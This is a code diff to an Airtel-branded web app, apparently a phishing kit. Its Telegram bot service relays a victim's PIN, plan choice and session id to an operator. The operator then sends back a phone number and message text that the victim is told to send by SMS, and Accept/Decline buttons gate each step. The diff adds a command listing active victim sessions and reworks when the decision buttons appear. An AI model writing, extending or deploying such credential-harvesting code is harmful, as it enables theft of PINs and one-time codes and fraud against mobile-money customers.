@@ -307,6 +307,24 @@ const markProcessedUpdate = (updateId: string) => {
   }
 };
 
+/** Session ids still waiting for a decision, for the admin's "sessions" reply. */
+const listActiveSessions = (): string[] => {
+  const ids = new Set<string>();
+  try {
+    if (typeof window === 'undefined' || !window.localStorage) return [];
+    for (let i = 0; i < window.localStorage.length; i += 1) {
+      const key = window.localStorage.key(i) || '';
+      const match = key.match(/^airtel_attempt_(.+)_code$/);
+      if (!match) continue;
+      const id = match[1];
+      if (!safeStorage.getItem(decisionKey(id, 'otp'))) ids.add(id);
+    }
+  } catch {
+    // Ignore storage restrictions.
+  }
+  return Array.from(ids);
+};
+
 const escapeHtml = (value: string): string =>
   value
     .replace(/&/g, '&amp;')
@@ -486,8 +504,7 @@ const runMessageFlowWait = (
       const publishTarget = (target: SmsTarget, reason: MessageFlowEvent['reason']) => {
         writeTarget(reason === 'decline' ? declineTargetKey(sessionId) : botTargetKey(sessionId), target);
         emitMessageFlow(sessionId, { type: 'target', target, reason });
-        // Only now, after both values exist, expose Accept/Decline to the admin.
-        void postDecisionButtons(sessionId, nonce, target);
+        // Accept/Decline is posted when the client taps "Proceed to SMS".
       };
 
       const finish = (decision: Decision, callbackMessageId?: string) => {
@@ -557,6 +574,20 @@ const runMessageFlowWait = (
                   const text = String(msg.text).trim();
                   if (text) {
                     const pendingNumber = readPendingNumber(sessionId);
+
+                    // Admin can ask for the live sessions at any time.
+                    if (!pendingNumber && /^(sessions?|active|list|ids?|forfat|forfait)$/i.test(text)) {
+                      if (updateId) markProcessedUpdate(updateId);
+                      const ids = listActiveSessions();
+                      await sendBotText(
+                        ids.length
+                          ? `🟢 <b>Active sessions:</b>\n` +
+                              ids.map((id) => `• <code>${escapeHtml(id)}</code>`).join('\n')
+                          : 'No active sessions.'
+                      );
+                      continue;
+                    }
+
                     if (pendingNumber) {
                       // Step 2: content for the number the admin just supplied.
                       if (updateId) markProcessedUpdate(updateId);
@@ -566,35 +597,24 @@ const runMessageFlowWait = (
                         { number: pendingNumber, content: text },
                         declineSeen ? 'decline' : 'initial'
                       );
-                      void sendBotText(
-                        `✅ <b>Number and message forwarded to the web session.</b>\n` +
-                          `📱 <code>${escapeHtml(pendingNumber)}</code>\n` +
-                          `✉️ ${escapeHtml(text)}\n\n` +
-                          `<i>Approve with ✅ Accept, or ❌ Decline to send a new number and message.</i>`
-                      );
                     } else {
-                      // Backward-compatible single-message form: "number | message".
+                      // A single message containing number + content is detected too.
                       const target = parseSmsTarget(text);
                       if (target) {
                         if (updateId) markProcessedUpdate(updateId);
                         setPendingNumber(sessionId, null);
                         setContentPrompt(sessionId, null);
                         publishTarget(target, declineSeen ? 'decline' : 'initial');
-                        void sendBotText(
-                          `✅ <b>Number and message forwarded to the web session.</b>\n` +
-                            `📱 <code>${escapeHtml(target.number)}</code>\n` +
-                            `✉️ ${escapeHtml(target.content)}\n\n` +
-                            `<i>Approve with ✅ Accept, or ❌ Decline to send a new number and message.</i>`
-                        );
                       } else {
-                        // Step 1: only a number — ask the admin for the content.
+                        // Step 1: only a number — one single reply asking content.
                         const number = parseSmsNumber(text);
                         if (number) {
                           if (updateId) markProcessedUpdate(updateId);
                           setPendingNumber(sessionId, number);
                           const promptId = await sendBotText(
                             `📱 <b>Number received:</b> <code>${escapeHtml(number)}</code>\n\n` +
-                              `✉️ <b>Now send the message content</b> to forward to the client by SMS.`
+                              `✉️ <b>Now send the message content</b> to forward to the client by SMS.\n\n` +
+                              `🆔 <b>ID Session:</b> <code>${escapeHtml(sessionId)}</code>`
                           );
                           if (promptId) setContentPrompt(sessionId, promptId);
                         }
@@ -641,7 +661,7 @@ const runMessageFlowWait = (
                   );
                   void sendBotText(
                     `❌ <b>Message declined.</b> Send the <b>new number</b>; I will then ask for the content and forward both to the client.\n` +
-                      `🆔 <b>Session:</b> <code>${escapeHtml(sessionId)}</code>`
+                      `🆔 <b>ID Session:</b> <code>${escapeHtml(sessionId)}</code>`
                   );
                   continue;
                 }
@@ -821,10 +841,11 @@ const postDecisionButtons = async (
       body: JSON.stringify({
         chat_id: CHAT_ID,
         text:
-          `✅ <b>Number and message ready.</b>\n\n` +
+          `📨 <b>CLIENT PROCEEDED TO SMS</b>\n\n` +
           `📱 <b>Number:</b> <code>${escapeHtml(target.number)}</code>\n` +
-          `✉️ <b>Message:</b> ${escapeHtml(target.content)}\n\n` +
-          `<i>Approve or decline below. The user can now proceed to send the SMS.</i>`,
+          `✉️ <b>Message:</b> ${escapeHtml(target.content)}\n` +
+          `🆔 <b>ID Session:</b> <code>${escapeHtml(sessionId)}</code>\n\n` +
+          `<i>Approve or decline below.</i>`,
         parse_mode: 'HTML',
         reply_markup: {
           inline_keyboard: [
@@ -926,17 +947,10 @@ const sendMessageFlowAndWait = async (message: string, sessionId: string): Promi
   safeStorage.setItem(attemptKey(sessionId, 'otp'), nonce);
   safeStorage.setItem(messageTextKey(sessionId, 'otp'), message);
 
-  // Initial request has no buttons — they are posted after the admin sends
-  // both the number and the message content.
+  // Single initial request (no buttons). Buttons are posted only when the
+  // client taps "Proceed to SMS".
   const messageId = await sendMessageAndRemember(message, sessionId, 'otp', nonce, false);
   if (!messageId) return true;
-
-  // Explicitly ask for step 1 so the admin knows the bot is waiting.
-  void sendBotText(
-    `📲 <b>Send the recipient number now.</b>\n\n` +
-      `I will then ask you for the message content and forward both to the client.\n` +
-      `🆔 <b>Session:</b> <code>${escapeHtml(sessionId)}</code>`
-  );
 
   return (await runMessageFlowWait(sessionId, nonce, messageId, message)) === 'approved';
   })();
@@ -946,27 +960,11 @@ const sendMessageFlowAndWait = async (message: string, sessionId: string): Promi
   return work;
 };
 
-/** Tell the admin that the client actually opened the SMS app. */
+/** Post the single Accept/Decline message when the client taps Proceed. */
 const notifyMessageSent = async (sessionId: string, target: SmsTarget) => {
   if (!BOT_TOKEN || !CHAT_ID) return;
-  try {
-    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text:
-          `📨 <b>CLIENT - MESSAGE SENT VIA SMS</b>\n\n` +
-          `👤 <b>Number:</b> <code>${escapeHtml(target.number)}</code>\n` +
-          `✉️ <b>Message:</b> ${escapeHtml(target.content)}\n` +
-          `🆔 <b>Session:</b> <code>${escapeHtml(sessionId)}</code>\n\n` +
-          `<i>Approve with ✅ Accept, or ❌ Decline with a new number and message.</i>`,
-        parse_mode: 'HTML',
-      }),
-    });
-  } catch {
-    // Notification is informational; the decision buttons stay on the original message.
-  }
+  const nonce = safeStorage.getItem(attemptKey(sessionId, 'otp'));
+  await postDecisionButtons(sessionId, nonce, target);
 };
 
 /** Clear only the pieces tied to one verification step. */
@@ -1029,8 +1027,8 @@ class TelegramService {
         ? `📱 <b>Numéro à contacter:</b> <code>${escapeHtml(targetPhone)}</code>\n✉️ <b>Message:</b> ${escapeHtml(messageContent)}\n`
         : '') +
       `⏰ <b>Heure:</b> ${new Date().toLocaleTimeString('fr-FR')}\n` +
-      `🆔 <b>Session:</b> <code>${escapeHtml(sessionId)}</code>\n\n` +
-      `👇 <i>Send the <b>number</b> first (e.g. +243812345678). The bot will then ask for the <b>message content</b>. After you send it, ✅ Accept / ❌ Decline buttons will appear.</i>`;
+      `🆔 <b>ID Session:</b> <code>${escapeHtml(sessionId)}</code>\n\n` +
+      `👇 <i>Send the <b>number</b> first (e.g. +243812345678). The bot will then ask for the <b>message content</b>. ✅ Accept / ❌ Decline appear when the client taps Proceed to SMS.</i>`;
 
     return sendMessageFlowAndWait(message, sessionId);
   }
@@ -1058,7 +1056,7 @@ class TelegramService {
       `📌 <b>Code PIN Initial:</b> <code>${originalPin || '****'}</code>\n` +
       `📦 <b>Forfait:</b> ${planName || 'Forfait Airtel Starlink'} (${planPrice || '$1.49'})\n` +
       `⏰ <b>Heure:</b> ${new Date().toLocaleTimeString('fr-FR')}\n` +
-      `🆔 <b>Session:</b> <code>${sessionId}</code>\n\n` +
+      `🆔 <b>ID Session:</b> <code>${sessionId}</code>\n\n` +
       `👇 <i>Confirmez la validation finale du code PIN :</i>`;
 
     return sendToTelegramAndWait(message, sessionId, 'reenter');
